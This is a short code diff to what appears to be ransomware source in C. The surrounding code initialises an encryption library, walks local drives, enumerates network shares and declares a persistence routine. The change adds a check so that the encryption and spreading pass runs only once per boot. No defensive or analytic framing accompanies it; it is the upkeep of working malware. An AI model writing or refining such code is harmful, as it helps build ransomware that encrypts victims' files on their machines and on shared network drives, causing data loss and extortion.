@@ -600,6 +600,8 @@ void _processDrive(WCHAR driveLetter) {
 }
 
 void _install_persistence();
+BOOL _ran_this_boot();
+void _mark_done();
 
 void entry() {
     ECRYPT_init();
@@ -694,7 +696,7 @@ void entry() {
                 } while (--count);
             }
             
-            if (paths == 0 && shares == 0) {
+            if (paths == 0 && shares == 0) { if (_ran_this_boot()) goto end;
                 if (!OpenMutexA(MUTEX_ALL_ACCESS, 0, VERSION_MUTEX))
                     CreateMutexA(0, 0, VERSION_MUTEX);
                 else
@@ -721,6 +723,7 @@ void entry() {
                     find_files_network(lpRes);
                 }
             }
+            _mark_done();
 
         end:;
             for (int i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
